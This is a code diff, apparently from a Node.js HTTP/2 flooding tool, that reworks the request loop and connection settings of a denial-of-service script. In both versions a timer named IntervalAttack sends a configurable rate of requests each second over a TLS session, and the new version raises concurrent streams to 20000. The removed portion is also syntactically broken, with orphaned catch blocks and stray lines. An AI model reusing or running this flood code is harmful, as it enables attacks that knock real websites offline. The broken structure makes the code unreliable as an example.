+            protocol: "https:",
+            settings: {
+            headerTableSize: 65536,
+            maxConcurrentStreams: 1000,
+            initialWindowSize: 6291456,
+            maxHeaderListSize: 262144,
+            enablePush: false
+          },
+             maxSessionMemory: 64000,
+             maxDeflateDynamicTableSize: 4294967295,
+             createConnection: () => tlsConn,
+             socket: connection,
+         });
  
          client.settings({
-    headerTableSize: 65536,
-    maxConcurrentStreams: 1000, // Isse 1000-2000 ke beech rakhna zyada stable hai
-    initialWindowSize: 15728640, // 15MB window size (Zyada throughput ke liye)
-    maxFrameSize: 16384,        // Standard max frame size add kiya gaya hai
-    maxHeaderListSize: 262144,
-    enablePush: false
-});
-
+            headerTableSize: 65536,
+            maxConcurrentStreams: 20000,
+            initialWindowSize: 6291456,
+            maxHeaderListSize: 262144,
+            enablePush: false
+          });
  
          client.on("connect", () => {
-    console.log("Connected! Starting requests...");
-
-    const IntervalAttack = setInterval(() => {
-        // Agar client destroy ho chuka hai toh interval rok dein
-        if (client.destroyed) {
-            clearInterval(IntervalAttack);
-            return;
-        }
-
-        for (let i = 0; i < args.Rate; i++) {
-            const request = client.request(headers);
-
-            // Sirf ek baar handle karne ke liye 'once' use karein
-            request.once("response", (response) => {
-                // Response data ko consume karna zaroori hai memory release karne ke liye
-                response.on("data", () => {}); 
-                response.on("end", () => {
-                    request.close();
-                    request.destroy();
-                });
-            });
-
-            // Error handling zaroori hai taaki script crash na ho
-            request.on("error", (err) => {
-                request.destroy();
-            });
-
-            request.end();
-        }
-    }, 1000);
-});
-
+            const IntervalAttack = setInterval(() => {
+                for (let i = 0; i < args.Rate; i++) {
+                    const request = client.request(headers)
+                    
+                    .on("response", response => {
+                        request.close();
+                        request.destroy();
+                        return
+                    });
+    
+                    request.end();
+                }
+            }, 1000); 
+         });
  
-         client.on("close", (hadError) => {
-    if (hadError) {
-        console.log("Connection closed due to a transmission error.");
-    } else {
-        console.log("Connection closed cleanly.");
-    }
-
-    // Cleanup Logic
-    cleanupResources();
-});
-
-// Ek separate function banana behtar hai taaki ise "error" aur "close" dono jagah use kar sakein
-cleanupResources
-        
-        if (client && !client.destroyed) {
-            client.destroy();
-            console.log("Client resource destroyed.");
-        }
-    } catch (err) {
-        console.error("Cleanup mein error aaya:", err);
-    }
-}
-
+         client.on("close", () => {
+             client.destroy();
+             connection.destroy();
+             return
+         });
  
-         client.on("error", (error) => {
-    console.error("Client Error Details:", error); // Error log karna zaroori hai debugging ke liye
+         client.on("error", error => {
+             client.destroy();
+             connection.destroy();
+             return
+         });
+     });
+ }
 
-    try {
-        // Pehle connection check karein phir destroy karein
-        if (connection && typeof connection.destroy === 'function') {
-            connection.destroy();
-        }
-    } catch (connErr) {
-        console.error("Error while destroying connection:", connErr);
-    }
 
-    try {
-        // Client ko safely close karein
-        if (client && typeof client.destroy === 'function') {
-            client.destroy();
-        }
-    } catch (clientErr) {
-        console.error("Error while destroying client:", clientErr);
-    }
-
-    return; // Function exit
-});
